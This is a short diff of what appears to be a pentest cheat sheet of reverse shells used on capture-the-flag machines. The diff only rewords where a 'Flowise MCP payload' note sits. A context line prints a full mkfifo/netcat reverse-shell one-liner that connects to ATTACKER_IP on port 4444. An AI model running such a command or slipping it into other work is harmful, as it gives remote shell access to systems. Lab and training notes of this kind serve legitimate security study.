@@ -52,7 +52,9 @@ Used on: **Kobold**, **Silentium**, **CCTV**, **DevArea**
 ```bash
 rm /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc ATTACKER_IP 4444 >/tmp/f
 ```
-Used on: **Silentium** (Flowise MCP payload)
+Used on: **Silentium**
+
+Flowise MCP payload.
 
 ### Classic `-e` reverse shell
 <!-- cmd: linux -->
